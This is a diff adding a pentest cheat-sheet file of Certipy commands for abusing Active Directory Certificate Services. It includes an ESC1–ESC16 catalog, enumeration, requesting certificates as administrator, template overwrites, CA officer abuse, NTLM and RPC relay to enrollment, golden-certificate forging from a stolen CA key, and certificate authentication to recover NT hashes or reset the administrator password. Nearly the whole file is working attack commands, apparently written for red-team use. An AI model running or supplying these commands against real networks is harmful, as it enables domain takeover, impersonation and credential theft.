@@ -1,0 +1,111 @@
+% ad, adcs, certipy, esc
+@ vars-common
+
+; Source: Orange Cyberdefense AD mindmap (ADCS column). ESC reference:
+; https://github.com/ly4k/Certipy and https://posts.specterops.io/certified-pre-owned
+;
+; ESC catalog (certipy find -vulnerable auto-labels these):
+;  ESC1  template allows SAN + client-auth, low-priv enroll   -> req -upn admin
+;  ESC2  template has Any Purpose / SubCA EKU                  -> like ESC1/ESC3
+;  ESC3  Enrollment Agent cert -> request on behalf of anyone  -> -on-behalf-of
+;  ESC4  write access over a template -> make it ESC1          -> template -write
+;  ESC5  control of a PKI object (CA server/AD container)      -> depends
+;  ESC6  CA has EDITF_ATTRIBUTESUBJECTALTNAME2 -> SAN on any   -> like ESC1
+;  ESC7  ManageCA/ManageCertificates -> approve/enable         -> ca -add-officer
+;  ESC8  HTTP web-enrollment -> NTLM relay to it               -> relay (coerce)
+;  ESC9  no-security-extension + UPN remap                     -> account -upn
+;  ESC10 weak cert mappings (StrongCertificateBinding/UPN)     -> account -upn
+;  ESC11 IF_ENFORCEENCRYPTICERTREQUEST off -> RPC relay        -> relay rpc://
+;  ESC13 OID group link -> cert grants group membership        -> req vuln template
+;  ESC14 write on altSecurityIdentities (explicit mapping)
+;  ESC15 (CVE-2024-49019) v1 schema + app-policies (EKUwu)    -> req --application-policies
+;  ESC16 security-extension disabled CA-wide                   -> like ESC9
+
+$ ca_name: if [[ ! -z $ca_name ]]; then echo $ca_name; fi
+$ template: if [[ ! -z $template ]]; then echo $template; fi
+$ pfx_file: fdfind -t f -e pfx . 2>/dev/null
+
+; ---- Enumerate ----
+
+# certipy: find CAs and templates, flag vulnerable ones
+certipy find -u '<user>@<domain>' -p '<password>' -dc-ip <dc_ip> -vulnerable -stdout
+
+# certipy: full output to files (text/json/csv)
+certipy find -u '<user>@<domain>' -p '<password>' -dc-ip <dc_ip>
+
+# certipy: only enabled templates, hide default admin-only ones, JSON out
+certipy find -u '<user>@<domain>' -p '<password>' -dc-ip <dc_ip> -enabled -hide-admins -json
+
+# certipy: enumerate via LDAPS if plain LDAP is blocked / for channel binding
+certipy find -u '<user>@<domain>' -p '<password>' -dc-ip <dc_ip> -vulnerable -stdout -ldap-scheme ldaps
+
+# certipy: pass-the-hash / use a Kerberos ticket instead of a password
+certipy find -u '<user>@<domain>' -hashes ':<hash>' -dc-ip <dc_ip> -vulnerable -stdout
+
+# via nxc
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M adcs
+
+; ---- ESC1: template allows SAN, client auth, low-priv enroll ----
+
+# request a cert for another user via SAN
+certipy req -u '<user>@<domain>' -p '<password>' -target <ca_host> -ca '<ca_name>' -template '<template>' -upn 'administrator@<domain>'
+
+; ---- ESC3: enrollment agent, request on behalf of ----
+
+# get the enrollment agent cert, then request for a target
+certipy req -u '<user>@<domain>' -p '<password>' -target <ca_host> -ca '<ca_name>' -template '<template>' -on-behalf-of '<domain>\administrator' -pfx <pfx_file>
+
+; ---- ESC4: write access over a template (make it ESC1, then restore) ----
+
+# overwrite template config to a vulnerable state
+certipy template -u '<user>@<domain>' -p '<password>' -template '<template>' -write-default-configuration
+
+; ---- ESC6 / ESC9 / ESC10 / ESC16: account & mapping abuses ----
+
+# manipulate a controlled account's UPN then request (see certipy wiki for the full chain)
+certipy account update -u '<user>@<domain>' -p '<password>' -user '<target_account>' -upn 'administrator'
+
+; ---- ESC7: CA officer / ManageCA ----
+
+# add yourself as officer, enable a template, issue a held request
+certipy ca -u '<user>@<domain>' -p '<password>' -ca '<ca_name>' -add-officer '<user>'
+
+; ---- ESC8 / ESC11: relay to web/RPC enrollment ----
+
+# relay HTTP enrollment (pair with a coercion from ad-coercion-relay)
+certipy relay -target 'http://<ca_host>' -template DomainController
+
+# relay RPC enrollment (ICPR)
+certipy relay -target 'rpc://<ca_host>' -ca '<ca_name>'
+
+; ---- Golden Certificate (compromised CA) ----
+
+# back up the CA private key
+certipy ca -u '<user>@<domain>' -hashes ':<hash>' -ca '<ca_name>' -backup
+
+# forge a cert for any user from the CA key
+certipy forge -ca-pfx '<ca_name>.pfx' -upn 'administrator@<domain>'
+
+; ---- Use the cert: authenticate and recover NT hash ----
+
+# authenticate with a pfx to get a TGT (and the NT hash via UnPAC)
+certipy auth -pfx <pfx_file> -dc-ip <dc_ip>
+
+# fix clock skew first if PKINIT fails with KRB_AP_ERR_SKEW
+sudo ntpdate <dc_ip>
+
+; ---- PKINIT blocked? authenticate over Schannel (LDAPS) instead ----
+; Use this when `certipy auth` reaches the KDC but it refuses a TGT, e.g.
+; KDC_ERR_KEY_EXPIRED ("password has expired") or a disabled-for-Kerberos
+; account. Schannel binds with the cert over LDAPS and ignores password expiry.
+
+# open an LDAP shell authenticated by the cert (Schannel)
+certipy auth -pfx <pfx_file> -dc-ip <dc_ip> -ldap-shell
+
+; In the ldap-shell (type `help`), e.g. reset the account's own password:
+;   change_password administrator <new_password>
+; then PKINIT works, or just use the new password directly.
+
+# split the pfx into cert + key for other Schannel tools (passthecert etc.)
+certipy cert -pfx <pfx_file> -nokey -out user.crt
+certipy cert -pfx <pfx_file> -nocert -out user.key
